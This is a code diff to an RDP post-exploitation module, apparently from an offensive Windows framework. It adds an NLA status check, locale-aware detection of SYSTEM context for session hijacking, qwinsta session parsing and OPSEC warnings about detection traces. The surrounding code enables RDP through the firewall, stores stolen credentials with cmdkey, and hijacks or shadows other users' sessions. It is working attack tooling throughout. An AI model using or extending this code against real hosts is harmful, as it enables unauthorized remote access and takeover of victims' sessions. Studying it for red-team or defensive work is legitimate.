@@ -42,6 +42,7 @@ MITRE ATT&CK:
 
 from __future__ import annotations
 
+import re
 from datetime import UTC, datetime
 from typing import Any
 
@@ -60,6 +61,7 @@ from winxploit.core.module_result import (
     ModuleResult,
     SessionInfo,
 )
+from winxploit.utils.locale import is_system_user, sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -96,6 +98,19 @@ _ENABLE_RDP_REG = (
 _ENABLE_RDP_FW = (
     'netsh advfirewall firewall set rule group="Remote Desktop" '
     'new enable=Yes'
+)
+
+# NLA (Network Level Authentication) status registry query
+_NLA_REG_QUERY = (
+    'reg query "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server'
+    '\\WinStations\\RDP-Tcp" /v UserAuthentication 2>nul'
+)
+
+# Regex for robust qwinsta line parsing.
+# Matches lines like: " rdp-tcp#0  user1  1  Active"
+# or ">console  user2  0  Active"
+_QWINSTA_LINE_RE = re.compile(
+    r'[> ]*([\w#-]+)\s+(\S+)\s+(\d+)\s+(\w+)'
 )
 
 
@@ -310,6 +325,15 @@ class RDPModule(BaseModule):
                 error="Either PASSWORD or NTLM_HASH is required for RDP connect"
             )
 
+        # Sanitize password input to prevent command injection
+        if password:
+            try:
+                password = sanitize_command_arg(password)
+            except ValueError as exc:
+                return ModuleResult.failure(
+                    error=f"Password sanitization failed: {exc}"
+                )
+
         try:
             output_lines.append(f"[*] Target: {rhost}:{port}")
             output_lines.append(f"[*] Credentials: {domain}\\{username}")
@@ -326,9 +350,26 @@ class RDPModule(BaseModule):
             output_lines.append(f"[+] RDP port {port} is accessible")
             output_lines.append("")
 
+            # Check NLA status on target
+            nla_status = await self._check_nla(session, rhost)
+            if nla_status is not None:
+                output_lines.append(
+                    f"[*] NLA (Network Level Authentication): "
+                    f"{'enabled' if nla_status else 'disabled'}"
+                )
+                output_lines.append("")
+
             if password:
                 # Store credentials via cmdkey
+                # OPSEC: Password is passed via cmdkey /pass: flag.
+                # On newer Windows, cmdkey arguments are not visible in
+                # process listing, but the credential is stored in
+                # Credential Manager and leaves a forensic artifact.
                 output_lines.append("[*] Storing credentials via cmdkey ...")
+                output_lines.append(
+                    "[!] OPSEC: Password passed to cmdkey on command line -- "
+                    "visible in process creation events"
+                )
 
                 cmdkey_cmd = _CMDKEY_ADD.format(
                     host=rhost, domain=domain,
@@ -430,9 +471,9 @@ class RDPModule(BaseModule):
             output_lines.append("[*] Verifying execution context ...")
 
             whoami_result = await self._exec(session, "whoami")
-            current_user = whoami_result[0].strip().lower()
+            current_user = whoami_result[0].strip()
 
-            if "system" not in current_user:
+            if not is_system_user(current_user):
                 output_lines.append(
                     f"[!] Current context: {current_user}"
                 )
@@ -614,8 +655,18 @@ class RDPModule(BaseModule):
                 )
 
             # Step 3: Shadow session
+            # NOTE: Shadow requires the following Group Policy setting:
+            # Computer Configuration > Administrative Templates >
+            # Windows Components > Remote Desktop Services >
+            # Remote Desktop Session Host > Connections >
+            # "Set rules for remote control of Remote Desktop Services
+            # user sessions" must be enabled with appropriate permissions.
             output_lines.append(
                 f"[*] Shadowing session {target_session_id} ..."
+            )
+            output_lines.append(
+                "[*] Note: Shadow requires Group Policy to allow "
+                "remote control of user sessions"
             )
 
             shadow_cmd = _SHADOW_CMD.format(
@@ -698,11 +749,11 @@ class RDPModule(BaseModule):
         self, session: Any, rhost: str, target_session_id: int | None
     ) -> CheckResult:
         """Check readiness for session hijacking."""
-        # Verify SYSTEM context
+        # Verify SYSTEM context (locale-aware)
         whoami_result = await self._exec(session, "whoami")
-        current_user = whoami_result[0].strip().lower()
+        current_user = whoami_result[0].strip()
 
-        if "system" not in current_user:
+        if not is_system_user(current_user):
             return CheckResult.not_vulnerable(
                 details=(
                     f"Session hijacking requires SYSTEM. "
@@ -864,6 +915,9 @@ class RDPModule(BaseModule):
     def _parse_qwinsta_line(line: str) -> dict[str, Any] | None:
         """Parse a single qwinsta output line into a session dict.
 
+        Uses regex for robust parsing across different qwinsta output
+        formats and locales.
+
         Returns:
             dict with ``id``, ``username``, ``state``, ``session_name``
             keys, or None if parsing fails.
@@ -873,24 +927,36 @@ class RDPModule(BaseModule):
         #  rdp-tcp#0  user1  2  Active
         #  rdp-tcp  3  Listen
         #  2  Disc
-        line = line.lstrip(">")  # Remove active session marker
 
-        parts = line.split()
+        # Try the regex pattern first for robust matching
+        m = _QWINSTA_LINE_RE.match(line)
+        if m:
+            return {
+                "session_name": m.group(1),
+                "username": m.group(2),
+                "id": int(m.group(3)),
+                "state": m.group(4),
+            }
+
+        # Fallback: handle lines without a username (e.g., "rdp-tcp  3  Listen")
+        line_clean = line.lstrip("> ")
+        parts = line_clean.split()
         if not parts:
             return None
 
         try:
-            # Try to find the session ID (numeric value)
             for i, part in enumerate(parts):
                 if part.isdigit():
                     session_id = int(part)
-                    username = parts[i - 1] if i > 0 and not parts[i - 1].isdigit() else ""
+                    # If digit is at position 0 or 1 with no username
+                    username = ""
+                    if i > 0 and not parts[i - 1].isdigit():
+                        # Check if previous part looks like a session name
+                        # (contains letters) vs a username
+                        if i > 1:
+                            username = parts[i - 1]
                     state = parts[i + 1] if i + 1 < len(parts) else "Unknown"
-                    session_name = parts[0] if i > 1 else ""
-
-                    # Filter out non-user sessions
-                    if session_name.lower() in ("services", "") and not username:
-                        session_name = parts[0] if parts else ""
+                    session_name = parts[0] if i > 0 else ""
 
                     return {
                         "id": session_id,
@@ -902,3 +968,25 @@ class RDPModule(BaseModule):
             pass
 
         return None
+
+    async def _check_nla(
+        self, session: Any, host: str
+    ) -> bool | None:
+        """Check NLA (Network Level Authentication) status on the target.
+
+        Returns:
+            ``True`` if NLA is enabled, ``False`` if disabled,
+            ``None`` if the check failed.
+        """
+        try:
+            stdout, _, rc = await self._exec(session, _NLA_REG_QUERY)
+            if rc != 0 or not stdout:
+                return None
+            # UserAuthentication = 1 means NLA is enabled
+            if "0x1" in stdout:
+                return True
+            if "0x0" in stdout:
+                return False
+            return None
+        except Exception:
+            return None
